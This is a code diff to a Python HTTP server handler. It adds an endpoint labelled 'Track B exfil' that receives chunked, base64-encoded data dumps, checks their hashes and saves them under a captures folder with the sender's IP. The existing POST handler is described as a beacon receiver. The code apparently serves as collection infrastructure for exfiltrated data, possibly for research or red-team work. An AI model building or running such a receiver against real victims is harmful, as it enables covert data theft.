@@ -490,15 +490,53 @@ class DualDirHandler(SimpleHTTPRequestHandler):
     def log_message(self, fmt, *args):  # silence default per-request logging
         pass
 
+    def _dump_chunk(self, body):
+        """Track B exfil: /dump/chunk {seq,total,base,sha256,data_b64}."""
+        import base64 as _b64
+        import datetime as _dt
+        import hashlib as _hashlib
+        import json as _json
+        try:
+            record = _json.loads(body.decode("utf-8", "replace"))
+            seq = int(record["seq"])
+            total = int(record["total"])
+            data = _b64.b64decode(record["data_b64"])
+            digest = _hashlib.sha256(data).hexdigest()
+            ok = digest == record.get("sha256", "").lower()
+            chunk_dir = os.path.join(os.path.dirname(self.overrides_dir) or ".", "captures", "dumpchunks")
+            os.makedirs(chunk_dir, exist_ok=True)
+            prefix = f"{int(record.get('base', 0)):x}"
+            with open(os.path.join(chunk_dir, f"{prefix}_seq{seq:05d}.bin"), "wb") as fh:
+                fh.write(data)
+            with open(os.path.join(chunk_dir, f"{prefix}_manifest.jsonl"), "a", encoding="utf-8") as fh:
+                fh.write(_json.dumps({
+                    "time": _dt.datetime.now().isoformat(timespec="seconds"),
+                    "ip": self.client_address[0], "seq": seq, "total": total,
+                    "base": record.get("base"), "sha256": digest,
+                    "sha_ok": ok, "size": len(data),
+                }) + chr(10))
+            self._log_http(f"POST {self.path} -> chunk {seq}/{total} ({len(data)}B) sha {'OK' if ok else 'MISMATCH'}")
+            self.send_response(204 if ok else 400)
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+        except Exception as exc:
+            self._log_http(f"POST {self.path} -> chunk ERROR {exc}")
+            self.send_response(400)
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+
     def do_POST(self):  # beacon receiver (sendBeacon never reads the response)
         import datetime as _dt
         body = b""
         try:
             length = int(self.headers.get("Content-Length", 0) or 0)
             if length:
-                body = self.rfile.read(min(length, 1 << 20))
+                body = self.rfile.read(min(length, 16 << 20))
         except Exception:
             pass
+        if self.path.startswith("/dump/chunk"):
+            self._dump_chunk(body)
+            return
         try:
             tag = self.path.strip("/").replace("beacon/", "", 1) or "UNKNOWN"
             stamp = _dt.datetime.now().strftime("%Y%m%d")
